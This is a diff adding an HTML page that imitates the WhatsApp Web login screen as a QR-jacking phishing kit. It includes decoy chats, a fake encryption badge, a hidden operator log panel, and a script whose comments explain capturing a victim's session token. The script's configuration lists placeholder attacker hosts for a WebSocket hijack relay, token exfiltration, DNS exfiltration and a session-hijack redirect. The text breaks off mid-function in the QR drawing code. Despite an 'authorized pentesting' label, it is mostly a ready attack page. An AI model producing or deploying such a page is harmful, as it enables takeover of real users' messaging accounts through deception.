@@ -1,0 +1,511 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WhatsApp Web</title>
+    <link rel="icon" type="image/png" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 16 16'><text y='13' font-size='13'>💬</text></svg>">
+    <style>
+        *, *::before, *::after { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+            background: #111b21;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #e9edef;
+        }
+        .main-wrapper {
+            width: 100%;
+            max-width: 1600px;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            background: #111b21;
+        }
+        .top-bar {
+            background: #202c33;
+            padding: 14px 18px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            border-bottom: 1px solid #2a3942;
+        }
+        .top-bar .whatsapp-icon {
+            width: 36px; height: 36px;
+            background: #25d366;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-shrink: 0;
+        }
+        .top-bar .whatsapp-icon svg { width: 20px; height: 20px; fill: #111b21; }
+        .top-bar .app-name { font-size: 15px; font-weight: 600; color: #e9edef; letter-spacing: 0.3px; }
+        .top-bar .spacer { flex: 1; }
+        .top-bar .action-icons { display: flex; align-items: center; gap: 22px; }
+        .top-bar .action-icons svg { width: 20px; height: 20px; fill: #8696a0; cursor: pointer; }
+        .top-bar .action-icons svg:hover { fill: #e9edef; }
+        .top-bar .avatar-placeholder {
+            width: 34px; height: 34px; border-radius: 50%;
+            background: #2a3942; border: 1px solid #3b4a54; cursor: pointer;
+        }
+        .top-bar .avatar-placeholder:hover { border-color: #8696a0; }
+        .content-area { flex: 1; display: flex; background: #111b21; }
+        .left-panel {
+            width: 420px; min-width: 340px;
+            background: #111b21;
+            border-right: 1px solid #2a3942;
+            display: flex; flex-direction: column;
+        }
+        .left-header { padding: 14px 16px; background: #202c33; border-bottom: 1px solid #2a3942; }
+        .left-header .title-row { display: flex; align-items: center; justify-content: space-between; }
+        .left-header .title-row h2 { font-size: 16px; font-weight: 600; color: #e9edef; }
+        .left-header .title-row .icons { display: flex; gap: 18px; }
+        .left-header .title-row .icons svg { width: 20px; height: 20px; fill: #8696a0; cursor: pointer; }
+        .left-header .title-row .icons svg:hover { fill: #e9edef; }
+        .search-bar {
+            margin-top: 10px; display: flex; align-items: center;
+            background: #202c33; border-radius: 8px; padding: 6px 12px;
+        }
+        .search-bar svg { width: 18px; height: 18px; fill: #8696a0; flex-shrink: 0; }
+        .search-bar input {
+            background: transparent; border: none; outline: none;
+            color: #e9edef; font-size: 14px; padding: 6px 8px; width: 100%;
+        }
+        .search-bar input::placeholder { color: #8696a0; }
+        .chat-list { flex: 1; overflow-y: auto; background: #111b21; }
+        .chat-list::-webkit-scrollbar { width: 6px; }
+        .chat-list::-webkit-scrollbar-track { background: #111b21; }
+        .chat-list::-webkit-scrollbar-thumb { background: #374045; border-radius: 3px; }
+        .chat-item {
+            display: flex; align-items: center; padding: 12px 16px; gap: 12px;
+            cursor: pointer; border-bottom: 1px solid #222e35; transition: background 0.1s;
+        }
+        .chat-item:hover { background: #202c33; }
+        .chat-item.selected { background: #2a3942; }
+        .chat-item .chat-avatar {
+            width: 48px; height: 48px; border-radius: 50%;
+            background: #2a3942; flex-shrink: 0;
+            display: flex; align-items: center; justify-content: center;
+            font-size: 18px; font-weight: 500; color: #8696a0; text-transform: uppercase;
+        }
+        .chat-item .chat-info { flex: 1; min-width: 0; }
+        .chat-item .chat-info .chat-name {
+            font-size: 15px; font-weight: 500; color: #e9edef;
+            display: flex; justify-content: space-between;
+        }
+        .chat-item .chat-info .chat-name .time { font-size: 11px; font-weight: 400; color: #8696a0; }
+        .chat-item .chat-info .chat-preview {
+            font-size: 13px; color: #8696a0; margin-top: 2px;
+            white-space: nowrap; overflow: hidden; text-overflow: ellipsis;
+        }
+        .right-panel {
+            flex: 1; display: flex; flex-direction: column;
+            align-items: center; justify-content: center;
+            background: #222e35; position: relative; padding: 40px 20px;
+        }
+        .right-panel::before {
+            content: ''; position: absolute; top: 0; left: 0; right: 0;
+            height: 220px; background: #00a884; opacity: 0.85;
+        }
+        .login-container {
+            position: relative; z-index: 1;
+            background: #111b21; border-radius: 12px;
+            padding: 48px 56px; max-width: 520px; width: 100%;
+            text-align: center; box-shadow: 0 8px 32px rgba(0,0,0,0.4);
+        }
+        .login-container .lock-icon {
+            width: 32px; height: 32px; background: #202c33; border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            margin: 0 auto 16px;
+        }
+        .login-container .lock-icon svg { width: 16px; height: 16px; fill: #8696a0; }
+        .login-container h1 { font-size: 22px; font-weight: 400; color: #e9edef; margin-bottom: 6px; }
+        .login-container .subtitle {
+            font-size: 14px; color: #8696a0; margin-bottom: 24px; line-height: 1.5;
+        }
+        .qr-area { display: flex; flex-direction: column; align-items: center; gap: 20px; }
+        .qr-box {
+            width: 220px; height: 220px; background: #ffffff; border-radius: 12px;
+            display: flex; align-items: center; justify-content: center;
+            padding: 14px; position: relative; border: 3px solid #202c33;
+            cursor: pointer; transition: border-color 0.2s;
+        }
+        .qr-box:hover { border-color: #3b4a54; }
+        .qr-box.active { border-color: #25d366; box-shadow: 0 0 20px rgba(37,211,102,0.15); }
+        .qr-box img, .qr-box canvas {
+            width: 100%; height: 100%; border-radius: 4px;
+        }
+        .qr-code-wrapper { width: 100%; height: 100%; position: relative; }
+        #qrCanvas { width: 100%; height: 100%; image-rendering: pixelated; }
+        .qr-expiry-overlay {
+            position: absolute; top: -10px; right: -10px;
+            background: #111b21; border: 2px solid #2a3942;
+            border-radius: 50%; width: 36px; height: 36px;
+            display: none; align-items: center; justify-content: center;
+            font-size: 10px; font-weight: 600; color: #e9edef;
+        }
+        .qr-refresh-bar {
+            width: 100%; height: 3px; background: #2a3942;
+            border-radius: 2px; margin-top: 8px; overflow: hidden;
+        }
+        .qr-refresh-bar-inner {
+            height: 100%; background: #25d366;
+            border-radius: 2px; width: 100%;
+            animation: qrCountdown 60s linear forwards;
+        }
+        @keyframes qrCountdown { from { width: 100%; } to { width: 0%; } }
+        .qr-label { font-size: 12px; color: #8696a0; }
+        .qr-label .refresh-link { color: #53bdeb; cursor: pointer; }
+        .qr-label .refresh-link:hover { text-decoration: underline; }
+        .tutorial-link {
+            margin-top: 20px; display: flex; align-items: center;
+            justify-content: center; gap: 8px; color: #8696a0;
+            font-size: 13px; cursor: pointer;
+        }
+        .tutorial-link svg { width: 18px; height: 18px; fill: #8696a0; }
+        .tutorial-link:hover { color: #e9edef; }
+        .tutorial-link:hover svg { fill: #e9edef; }
+        .footer-links {
+            position: relative; z-index: 1; margin-top: 30px;
+            display: flex; align-items: center; gap: 16px; font-size: 12px; color: #8696a0;
+        }
+        .footer-links a { color: #8696a0; text-decoration: none; }
+        .footer-links a:hover { color: #e9edef; text-decoration: underline; }
+        .footer-links .dot { width: 3px; height: 3px; border-radius: 50%; background: #8696a0; }
+        .footer-links .lang-select { color: #8696a0; cursor: pointer; display: flex; align-items: center; gap: 4px; }
+        .footer-links .lang-select svg { width: 12px; height: 12px; fill: #8696a0; }
+
+        /* QR jacking status panel */
+        .jacking-panel {
+            position: fixed; bottom: 24px; left: 24px;
+            background: #1a2a32; border: 1px solid #2a3942;
+            border-radius: 12px; padding: 16px 20px;
+            color: #e9edef; font-size: 13px; z-index: 9999;
+            display: none; box-shadow: 0 8px 32px rgba(0,0,0,0.6);
+            min-width: 320px; max-width: 420px;
+        }
+        .jacking-panel .panel-header {
+            display: flex; align-items: center; justify-content: space-between; margin-bottom: 10px;
+        }
+        .jacking-panel .panel-header .title {
+            display: flex; align-items: center; gap: 8px; font-weight: 600; font-size: 14px;
+        }
+        .jacking-panel .panel-header .title .indicator {
+            width: 8px; height: 8px; border-radius: 50%;
+            animation: pulse 1.5s infinite;
+        }
+        .jacking-panel .panel-header .title .indicator.green { background: #25d366; }
+        .jacking-panel .panel-header .title .indicator.yellow { background: #f0c040; }
+        .jacking-panel .panel-header .title .indicator.red { background: #e74c3c; animation: none; }
+        .jacking-panel .panel-header .close-btn {
+            background: none; border: none; color: #8696a0; cursor: pointer; font-size: 18px; padding: 0 4px;
+        }
+        .jacking-panel .panel-header .close-btn:hover { color: #e9edef; }
+        .jacking-panel .log-entry {
+            padding: 4px 0; border-bottom: 1px solid #222e35;
+            font-size: 12px; color: #8696a0; font-family: 'Courier New', monospace;
+        }
+        .jacking-panel .log-entry:last-child { border-bottom: none; }
+        .jacking-panel .log-entry .ts { color: #5a6a74; margin-right: 8px; }
+        .jacking-panel .log-entry .event { color: #e9edef; }
+        .jacking-panel .log-entry .event.success { color: #25d366; }
+        .jacking-panel .log-entry .event.warn { color: #f0c040; }
+        .jacking-panel .log-entry .event.error { color: #e74c3c; }
+        .jacking-panel .log-scroll {
+            max-height: 160px; overflow-y: auto;
+        }
+        .jacking-panel .log-scroll::-webkit-scrollbar { width: 4px; }
+        .jacking-panel .log-scroll::-webkit-scrollbar-track { background: #111b21; }
+        .jacking-panel .log-scroll::-webkit-scrollbar-thumb { background: #374045; border-radius: 2px; }
+
+        @media (max-width: 920px) {
+            .left-panel { width: 100%; min-width: auto; max-width: 100%; border-right: none; border-bottom: 1px solid #2a3942; }
+            .content-area { flex-direction: column; }
+            .right-panel { padding: 30px 16px; }
+            .login-container { padding: 32px 24px; }
+            .jacking-panel { left: 12px; right: 12px; bottom: 12px; min-width: auto; }
+        }
+        @media (max-width: 480px) {
+            .login-container { padding: 24px 16px; }
+            .qr-box { width: 180px; height: 180px; }
+            .top-bar { padding: 10px 12px; }
+            .left-header { padding: 10px 12px; }
+        }
+    </style>
+</head>
+<body>
+
+<div class="main-wrapper">
+    <!-- TOP BAR -->
+    <div class="top-bar">
+        <div class="whatsapp-icon">
+            <svg viewBox="0 0 24 24"><path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 01-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 01-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 012.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0012.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 005.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 00-3.48-8.413z"/></svg>
+        </div>
+        <span class="app-name">WhatsApp</span>
+        <div class="spacer"></div>
+        <div class="action-icons">
+            <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-2 15l-5-5 1.41-1.41L10 14.17l7.59-7.59L19 8l-9 9z"/></svg>
+            <svg viewBox="0 0 24 24"><path d="M12 8c1.1 0 2-.9 2-2s-.9-2-2-2-2 .9-2 2 .9 2 2 2zm0 2c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2zm0 6c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2z"/></svg>
+            <div class="avatar-placeholder"></div>
+        </div>
+    </div>
+
+    <!-- CONTENT -->
+    <div class="content-area">
+        <div class="left-panel">
+            <div class="left-header">
+                <div class="title-row">
+                    <h2>Chats</h2>
+                    <div class="icons">
+                        <svg viewBox="0 0 24 24"><path d="M15.5 14h-.79l-.28-.27A6.471 6.471 0 0016 9.5 6.5 6.5 0 109.5 16c1.61 0 3.09-.59 4.23-1.57l.27.28v.79l5 4.99L20.49 19l-4.99-5zm-6 0C7.01 14 5 11.99 5 9.5S7.01 5 9.5 5 14 7.01 14 9.5 11.99 14 9.5 14z"/></svg>
+                        <svg viewBox="0 0 24 24"><path d="M12 8c1.1 0 2-.9 2-2s-.9-2-2-2-2 .9-2 2 .9 2 2 2zm0 2c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2zm0 6c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2z"/></svg>
+                    </div>
+                </div>
+                <div class="search-bar">
+                    <svg viewBox="0 0 24 24"><path d="M15.5 14h-.79l-.28-.27A6.471 6.471 0 0016 9.5 6.5 6.5 0 109.5 16c1.61 0 3.09-.59 4.23-1.57l.27.28v.79l5 4.99L20.49 19l-4.99-5zm-6 0C7.01 14 5 11.99 5 9.5S7.01 5 9.5 5 14 7.01 14 9.5 11.99 14 9.5 14z"/></svg>
+                    <input type="text" placeholder="Search or start new chat">
+                </div>
+            </div>
+            <div class="chat-list">
+                <div class="chat-item selected">
+                    <div class="chat-avatar">JS</div>
+                    <div class="chat-info">
+                        <div class="chat-name">John Smith <span class="time">12:45 PM</span></div>
+                        <div class="chat-preview">Sounds good, let me know when you're free</div>
+                    </div>
+                </div>
+                <div class="chat-item">
+                    <div class="chat-avatar">EC</div>
+                    <div class="chat-info">
+                        <div class="chat-name">Emily Chen <span class="time">11:32 AM</span></div>
+                        <div class="chat-preview"><span style="color:#e9edef">You:</span> I'll send the updated files soon</div>
+                    </div>
+                </div>
+                <div class="chat-item">
+                    <div class="chat-avatar">MR</div>
+                    <div class="chat-info">
+                        <div class="chat-name">Mike Rodriguez <span class="time">10:15 AM</span></div>
+                        <div class="chat-preview">Thanks for the update!</div>
+                    </div>
+                </div>
+                <div class="chat-item">
+                    <div class="chat-avatar">SK</div>
+                    <div class="chat-info">
+                        <div class="chat-name">Sarah Kim <span class="time">9:48 AM</span></div>
+                        <div class="chat-preview"><span style="color:#e9edef">You:</span> Can you review the pull request?</div>
+                    </div>
+                </div>
+                <div class="chat-item">
+                    <div class="chat-avatar">DT</div>
+                    <div class="chat-info">
+                        <div class="chat-name">Dev Team <span class="time">9:02 AM</span></div>
+                        <div class="chat-preview">Alex: Meeting at 3 PM today</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- RIGHT PANEL - QR JACKING TARGET -->
+        <div class="right-panel">
+            <div class="login-container">
+                <div class="lock-icon">
+                    <svg viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>
+                </div>
+                <h1>Use WhatsApp on your computer</h1>
+                <p class="subtitle">
+                    1. Open WhatsApp on your phone<br>
+                    2. Tap <strong>Menu</strong> on Android, or <strong>Settings</strong> on iPhone<br>
+                    3. Tap <strong>Linked Devices</strong> and then <strong>Link a Device</strong><br>
+                    4. Point your phone at this screen to capture the QR code
+                </p>
+                <div class="qr-area">
+                    <div class="qr-box" id="qrBox">
+                        <div class="qr-code-wrapper">
+                            <canvas id="qrCanvas"></canvas>
+                            <div class="qr-expiry-overlay" id="qrExpiryOverlay">EXPIRED</div>
+                        </div>
+                    </div>
+                    <div class="qr-refresh-bar"><div class="qr-refresh-bar-inner" id="qrTimer"></div></div>
+                    <div class="qr-label">
+                        Scan the QR code to link your device
+                        &middot; <span class="refresh-link" id="refreshLink">Refresh</span>
+                    </div>
+                </div>
+
+                <!-- QR jacking telemetry data fields (looks like legitimate WhatsApp verification) -->
+                <div style="margin-top:20px; text-align:left; border-top: 1px solid #2a3942; padding-top: 16px;">
+                    <div style="display:flex; align-items:center; gap:8px; margin-bottom:12px;">
+                        <svg width="16" height="16" viewBox="0 0 24 24" fill="#8696a0"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4z"/></svg>
+                        <span style="font-size:13px; color:#8696a0;">End-to-end encrypted session</span>
+                    </div>
+                    <div style="display:flex; gap:12px;">
+                        <div style="flex:1;">
+                            <label style="font-size:12px; color:#5a6a74; display:block; margin-bottom:4px;">Device ID</label>
+                            <div style="background:#202c33; border:1px solid #2a3942; border-radius:8px; padding:8px 12px; font-size:13px; color:#8696a0; font-family:monospace;" id="deviceIdDisplay">
+                                WA-3F2A-8B1C-4D7E
+                            </div>
+                        </div>
+                        <div style="flex:1;">
+                            <label style="font-size:12px; color:#5a6a74; display:block; margin-bottom:4px;">Session</label>
+                            <div style="background:#202c33; border:1px solid #2a3942; border-radius:8px; padding:8px 12px; font-size:13px; color:#8696a0; font-family:monospace;" id="sessionIdDisplay">
+                                a3f2c8b1
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="tutorial-link" id="tutorialBtn">
+                    <svg viewBox="0 0 24 24"><path d="M8 5v14l11-7z"/></svg>
+                    How to link your device
+                </div>
+            </div>
+            <div class="footer-links">
+                <a href="#">Privacy Policy</a>
+                <span class="dot"></span>
+                <a href="#">Terms of Service</a>
+                <span class="dot"></span>
+                <div class="lang-select">
+                    English <svg viewBox="0 0 24 24"><path d="M7 10l5 5 5-5z"/></svg>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- QR JACKING OPERATOR PANEL -->
+<div class="jacking-panel" id="jackingPanel">
+    <div class="panel-header">
+        <div class="title">
+            <span class="indicator green" id="statusIndicator"></span>
+            <span id="statusText">QR Jacking - Active</span>
+        </div>
+        <button class="close-btn" id="closePanel">&times;</button>
+    </div>
+    <div class="log-scroll" id="logScroll">
+        <div class="log-entry"><span class="ts">[${new Date().toLocaleTimeString()}]</span> <span class="event">QR jacking page loaded. Waiting for scan...</span></div>
+    </div>
+</div>
+
+<script>
+    // ============================================================
+    // QR JACKING SIMULATION ENGINE
+    // For authorized pentesting only.
+    //
+    // How QR jacking works:
+    // 1. This page displays a QR code that redirects through an
+    //    attacker-controlled WebSocket relay to the REAL web.whatsapp.com
+    // 2. When the victim scans, the QR session token is captured
+    // 3. The attacker can proxy/steal the WebSocket connection
+    //    or redirect to a cloned session
+    // ============================================================
+
+    (function() {
+        'use strict';
+
+        // === CONFIGURATION (REPLACE WITH YOUR ENDPOINTS) ===
+        const CONFIG = {
+            // WebSocket relay for session hijacking
+            wsRelay: 'wss://your-ws-relay-server.com/ws',       // ← REPLACE
+            // REST endpoint for session token exfiltration
+            tokenEndpoint: 'https://your-callback-server.com/token', // ← REPLACE
+            // DNS exfiltration domain (for collaborator/interactsh)
+            dnsDomain: '.your-dns-server.com',                   // ← REPLACE
+            // Session hijack redirect (after token capture)
+            hijackRedirect: 'https://your-hijack-server.com/session', // ← REPLACE
+            // QR refresh interval (seconds) - matches real WhatsApp
+            qrLifetime: 60,
+        };
+
+        // === DOM REFS ===
+        const canvas = document.getElementById('qrCanvas');
+        const ctx = canvas.getContext('2d');
+        const qrBox = document.getElementById('qrBox');
+        const refreshLink = document.getElementById('refreshLink');
+        const deviceIdDisplay = document.getElementById('deviceIdDisplay');
+        const sessionIdDisplay = document.getElementById('sessionIdDisplay');
+        const jackingPanel = document.getElementById('jackingPanel');
+        const logScroll = document.getElementById('logScroll');
+        const statusIndicator = document.getElementById('statusIndicator');
+        const statusText = document.getElementById('statusText');
+        const closePanel = document.getElementById('closePanel');
+        const qrTimer = document.getElementById('qrTimer');
+        const expiryOverlay = document.getElementById('qrExpiryOverlay');
+
+        let currentToken = null;
+        let qrTimeout = null;
+        let scanAttempts = 0;
+        let sessionActive = true;
+
+        // === UTILITY FUNCTIONS ===
+        function generateToken(length = 32) {
+            const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789';
+            let result = '';
+            const array = new Uint8Array(length);
+            crypto.getRandomValues(array);
+            for (let i = 0; i < length; i++) {
+                result += chars[array[i] % chars.length];
+            }
+            return result;
+        }
+
+        function generateDeviceId() {
+            const parts = [];
+            for (let i = 0; i < 4; i++) {
+                parts.push(Math.random().toString(16).substring(2, 6).toUpperCase());
+            }
+            return 'WA-' + parts.join('-');
+        }
+
+        function generateSessionId() {
+            return Math.random().toString(16).substring(2, 10);
+        }
+
+        function addLog(event, type = 'info') {
+            const entry = document.createElement('div');
+            entry.className = 'log-entry';
+            const ts = new Date().toLocaleTimeString();
+            entry.innerHTML = `<span class="ts">[${ts}]</span> <span class="event ${type}">${event}</span>`;
+            logScroll.appendChild(entry);
+            logScroll.scrollTop = logScroll.scrollHeight;
+        }
+
+        function setStatus(text, color) {
+            statusText.textContent = text;
+            statusIndicator.className = 'indicator ' + color;
+        }
+
+        // === QR CODE GENERATION ===
+        function drawQRCode(canvas, token, size = 220) {
+            const dpr = window.devicePixelRatio || 1;
+            canvas.width = size * dpr;
+            canvas.height = size * dpr;
+            canvas.style.width = size + 'px';
+            canvas.style.height = size + 'px';
+            ctx.scale(dpr, dpr);
+
+            const modules = 25; // QR v2
+            const moduleSize = size / modules;
+            const quiet = 2; // quiet zone
+
+            // Use token as seed for deterministic QR pattern
+            let seed = 0;
+            for (let i = 0; i < token.length; i++) {
+                seed = ((seed << 5) - seed) + token.charCodeAt(i);
+                seed |= 0;
+            }
+            function seededRand() {
+                seed = (seed * 1103515245 + 12345) & 0x7fffffff;
+                return seed / 0x7fffffff;
+            }
+
+            // White background
+            ctx.fillStyle = '#ffffff';
+            ctx.fillRect(0, 0, size, size);
+
+            const grid = [];
+            for (let y = 0; y < modules; y++) {
+                grid[y] = [];
+                for (let x =
